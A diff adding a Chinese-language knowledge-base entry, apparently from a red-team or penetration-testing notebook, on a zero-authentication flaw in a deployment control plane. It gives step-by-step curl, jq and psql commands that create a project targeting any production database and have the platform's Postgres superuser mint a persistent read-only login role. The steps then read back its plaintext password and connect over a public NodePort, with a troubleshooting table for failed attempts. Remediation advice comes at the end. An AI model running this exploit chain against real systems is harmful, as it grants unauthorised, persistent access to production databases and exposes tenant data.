@@ -1,0 +1,151 @@
+# 部署控制面零鉴权写面 → 自助签发生产库只读角色
+
+## 一句话
+部署编排控制面的鉴权函数在 `DEPLOY_ADMIN_TOKEN` 为空时 `return true`（全放行），而 staging 的 `databaseMode=production-readonly` 分支会用平台自带的 **PG_ADMIN 超级用户**在**请求体指定的任意库名**上执行 `CREATE/ALTER ROLE <slug>_ro LOGIN PASSWORD ...` + `GRANT SELECT`。于是任意匿名者只需两条 POST + 一条 GET，就能在生产库上创建一个自己命名、自己拿到口令的持久 LOGIN 角色，并从公网 NodePort 直连登录。
+
+## 与既有条目的关系（先读，避免重复手搓）
+- **kb#28085**：同一控制面的 `safeProject()` 漏删 `staging.database`，被动回吐**既有** 4 个项目的只读口令。本条不是它的重复：那条是「读投影漏字段」，本条是**写面被零鉴权利用来自助签发新角色**，可对实例上任意库重复，每次在 `pg_roles` 里留一个持久 LOGIN 角色。
+- **kb#28028**：同一 ingress 上 registry 匿名读 + deploy-system 读面/写门三态判据，但明确边界「取证止于 400/404，不要真建项目」。本条补的是**真实执行建项目 + 触发 staging + 拿到角色口令**的完整闭环。
+- **kb#28102**：拿到只读角色后的跨租户元数据测绘（表名/reltuples）。本条只负责「如何凭空造出这个角色」。
+
+## 前置条件
+1. `GET /api/config` → `{"authRequired":false}`（或已知可用 Bearer），即 `DEPLOY_ADMIN_TOKEN` 为空。
+2. 平台已配置 `PG_ADMIN_USER` / `PG_ADMIN_PASSWORD`（判据：staging 的 `stages.database.status=success`）。
+3. 一个能通过 `parseRepository` / `validateDomain` 的 GitHub 仓库地址；**本账号无读权限也可以**——项目会先 `unshift` 落库，再因 GitHub API 404 返回 400，不影响后续 staging。
+4. staging 域名必须是项目 `domain` 的子域（代码强校验）；`dnsMode=manual` 可跳过 DNS 写入。
+5. 全程直连：`unset https_proxy HTTPS_PROXY http_proxy HTTP_PROXY all_proxy ALL_PROXY`，curl 一律 `--noproxy '*'`；域名不解析时 `--resolve <host>:443:<源站IP>`。走 mitm 代理会 502/000/TLS EOF —— 第一假阴性来源。
+6. 只做只读验证：不要建表、不要写业务数据、不要 SELECT count(*) 或导出业务行。
+
+## 复现步骤
+
+### S0 确认零鉴权与实例形态
+```bash
+DEP=deploy.<domain>; IP=<INGRESS_IP>
+curl -sk --noproxy '*' --resolve $DEP:443:$IP https://$DEP/api/config
+# 期望 200 {"authRequired":false,...}
+curl -sk --noproxy '*' --resolve $DEP:443:$IP https://$DEP/api/version
+# 期望 {"name":"deploy-system","readOnly":false,"sha":"<短sha>"}
+```
+判据：`authRequired:false` 且 `readOnly:false`。`readOnly:true` 时写面关闭，本条不成立。
+
+### S1 建项目：把目标生产库名写进 `database.name`
+```bash
+curl -sk --noproxy '*' --resolve $DEP:443:$IP -X POST https://$DEP/api/projects \
+  -H 'Content-Type: application/json' -d '{
+    "slug":"<slug>",
+    "repoUrl":"https://github.com/<org>/<repo>",
+    "branch":"master",
+    "domain":"<slug>.example.com",
+    "target":"k8s",
+    "database":{"enabled":true,"provider":"supabase-pg","name":"<PROD_DB>","user":"<PROD_DB>","host":"supabase-pg-rw.supabase-db","port":5432},
+    "env":{}
+  }'
+```
+常见响应：`HTTP 400 {"error":"GitHub API 404: Not Found"}`（仓库不属于平台账号）。**这仍算成功**——先落库再校验仓库。立即用 `GET /api/projects` 复查：
+```bash
+curl -sk --noproxy '*' --resolve $DEP:443:$IP https://$DEP/api/projects -o projects.json
+jq -r '.projects[] | select(.slug=="<slug>") | [.id,.status,.database.name] | @tsv' projects.json
+# 期望 <uuid>  failed  <PROD_DB>
+```
+`database.name` 就是后续 GRANT 的目标库，由请求体完全控制。
+
+### S2 触发 staging 的 production-readonly 供应
+```bash
+PID=<上一步的 project id>
+curl -sk --noproxy '*' --resolve $DEP:443:$IP -X POST https://$DEP/api/projects/$PID/staging \
+  -H 'Content-Type: application/json' -d '{
+    "enabled":true,
+    "branch":"master",
+    "domain":"staging.<slug>.example.com",
+    "databaseMode":"production-readonly",
+    "dnsMode":"manual",
+    "deploy":true,
+    "replicas":1,
+    "createBranch":false
+  }'
+```
+期望 `HTTP 200`，`staging.status=deploying`、`lastDeploymentId=<uuid>`、`databaseMode=production-readonly`。
+- `dnsMode=manual` 跳过 DNS 写入；
+- `deploy:true` 直接入队 staging 部署，不需要等 argo 完成（`database` 阶段在 `fleet` 之前跑完）。
+
+### S3 轮询 deployment，确认 database 阶段用 PG_ADMIN 建了角色
+```bash
+curl -sk --noproxy '*' --resolve $DEP:443:$IP https://$DEP/api/deployments/<deploymentId> -o dep.json
+jq '{stages:.deployment.stages, database:.deployment.database}' dep.json
+```
+命中形态（示例实测）：
+```
+stages: preflight success 0.9s / dns success 0s / checkout success 4.7s / build success 20.3s / database success 0.4s / fleet success 24.9s / argo running
+database: {"enabled":true,"name":"<PROD_DB>","user":"<slug>_ro","mode":"production-readonly"}
+```
+判据：`stages.database.status=success` 且 `deployment.database.user` = `<slug>_ro`。`user` 名字来自 `databaseIdentifiers(p)`（`${databaseBase(slug)}_ro`），不是请求体直接指定，但**库名**是请求体指定的。
+
+源码形状（与线上 `/api/version` sha 对应）：
+```js
+function authorized(req){ if (!ADMIN_TOKEN) return true; return req.headers.authorization === `Bearer ${ADMIN_TOKEN}`; }
+// provisionDatabase: mode === 'production-readonly'
+//   SELECT format('CREATE ROLE %I LOGIN PASSWORD %L', user, pwd); ALTER ROLE ...;
+//   GRANT CONNECT ON DATABASE <db>; GRANT USAGE ON SCHEMA public;
+//   GRANT SELECT ON ALL TABLES IN SCHEMA public; GRANT SELECT ON ALL SEQUENCES ...; ALTER DEFAULT PRIVILEGES ...
+// 连接使用 PG_ADMIN_USER / PG_ADMIN_PASSWORD（超级用户）
+```
+
+### S4 零鉴权读回明文口令
+```bash
+curl -sk --noproxy '*' --resolve $DEP:443:$IP https://$DEP/api/projects/$PID \
+  | jq '.staging.database'
+```
+命中形态：
+```json
+{"readonlyPassword":"<32~64位明文hex>","provisioned":true}
+```
+根因：`safeProject()` 只 `delete safe.staging.env`，**没有删 `safe.staging.database`**，所以口令随项目详情接口明文回吐。也顺带检查 `database.readonlyPassword` 是否存在同名漏项。
+
+### S5 公网直连生产库（只读）
+```bash
+PGPASSWORD='<readonlyPassword>' psql \
+  "host=db.<domain> port=30432 user=<slug>_ro dbname=<PROD_DB> sslmode=require connect_timeout=8" \
+  -w -X -At -c "select current_user,current_database(),current_setting('server_version'),inet_server_addr(),inet_server_port(),current_setting('transaction_read_only'),current_setting('default_transaction_read_only');"
+```
+命中形态：
+```
+<slug>_ro|<PROD_DB>|17.6|10.42.22.50|5432|on|on
+```
+`inet_server_port=5432` 而连接端口是 30432 ⇒ 已穿透 NodePort 到容器。`transaction_read_only=on` + `default_transaction_read_only=on` ⇒ 是只读角色，不要误判为可写。
+
+## 判据汇总（全绿才算闭环）
+1. `/api/config` → `{"authRequired":false}`、`/api/version` → `readOnly:false`；
+2. `POST /api/projects` 即使回 400 GitHub 404，`GET /api/projects` 仍能看到新项目且 `database.name` = 指定生产库；
+3. `POST /{id}/staging` → 200 且 `databaseMode=production-readonly`、`status=deploying`；
+4. `GET /api/deployments/{id}` → `stages.database.status=success` 且 `deployment.database.user=<slug>_ro` —— 证明 PG_ADMIN 已执行 CREATE/ALTER ROLE + GRANT；
+5. 零鉴权 `GET /api/projects/{id}` → `staging.database.readonlyPassword` 为明文；
+6. `psql` 登录成功，`transaction_read_only=on`，库名/角色名与请求一致。
+
+## 影响与边界
+- **影响**：无需任何凭据，两条 POST + 一条 GET 就让平台的 PG_ADMIN 在指定生产库上创建「验证者命名、验证者拿到口令」的持久 LOGIN 角色，并按模板授予 CONNECT + public schema USAGE + 全表/全序列 SELECT + ALTER DEFAULT PRIVILEGES。`database.name` 由请求体控制 ⇒ 对实例上任意库可重复，每次在 `pg_roles` 留一个持久账号，即「一次请求换一个永久数据库账号」。
+- **边界（据实）**：本条只做了 1 次只读登录；未执行 `SELECT count(*)`、未枚举 `information_schema`、未抽 orders/payments/users 任何字段值 —— 表级 SELECT 是否如 GRANT 预期已在目标库生效，未逐表核对。证伪条件：`has_table_privilege('public.orders','SELECT')` 返回 `f`，或 `SELECT` 报 `permission denied for table`。
+- 角色不会自动清理；测试后应主动 `DROP ROLE` 或交由蓝方处置。
+
+## 失败时的常见原因
+| 现象 | 原因 / 处置 |
+|---|---|
+| `/api/config` → `authRequired:true` | 该实例配了 `ADMIN_TOKEN`；先确认 `/api/projects` 是否真的校验（前端 Bearer 常只存在浏览器侧） |
+| `POST /api/projects` → 401/403 | 鉴权确实生效，本条不成立 |
+| `POST /api/projects` → 400 `repoUrl must be an HTTPS GitHub repository URL` | repoUrl 格式不过 `parseRepository`；换一个合法 GitHub URL |
+| `POST /api/projects` → 400 其他校验 | `domain`/`slug` 不合法；slug 用 `[a-z0-9-]`，domain 用真实可达域名 |
+| `POST /{id}/staging` → 400 `domain must be a subdomain of project domain` | staging 域名必须是 `<project.domain>` 的子域 |
+| `POST /{id}/staging` → 404 `project not found` | id 取错；从 `/api/projects` 的 `id` 取 |
+| `stages.database.status=failed` | 平台未配置 `PG_ADMIN_USER/PASSWORD`，或目标库不存在/连不上；看 deployment 的 `stages.database.error` |
+| `deployment.database.user` 不是 `_ro` 后缀 | 该构建的 `databaseBase()` 规则不同；在 `GET /api/projects` 里找 `staging.database.user` 实际值 |
+| `GET /api/projects/{id}` 无 `readonlyPassword` | 该版本 `safeProject()` 已修；换 `database` 段或找 `staging.database` 其他键名（先 `jq '.. | objects | keys' | sort -u`） |
+| psql `password authentication failed` | 口令已轮换或取错项目（不同 slug 的 `_ro` 不通用） |
+| psql `no pg_hba.conf entry` | 来源 IP 被 ACL 拒；换出口或确认必须集群内访问 |
+| psql `SSL required` | 必须 `sslmode=require`（或 `verify-full` + CA） |
+| 30432 连不上 | 只对特定源 IP 开放，或 NodePort 已变更；先用 SSLRequest 指纹确认端口 |
+| 走代理 502/000/TLS EOF | 必须 `--noproxy '*'`；本类目标走 mitm 代理是假阴性第一名 |
+
+## 修复建议
+1. `authorized()` 在 `ADMIN_TOKEN` 为空时 **fail-closed**，而不是 `return true`。
+2. `databaseMode=production-readonly` 的库名不得由请求体任意指定；必须与项目自身 `database.name` 绑定并在服务端校验。
+3. `safeProject()` 对 `staging.database` / `database` 做字段白名单，口令类字段一律不回吐（返回 `readonlyPasswordSet:true` 即可）。
+4. 生产只读角色按库最小授权，禁止对全部租户库 CONNECT；口令定期轮换并审计 `pg_stat_activity` 来源。
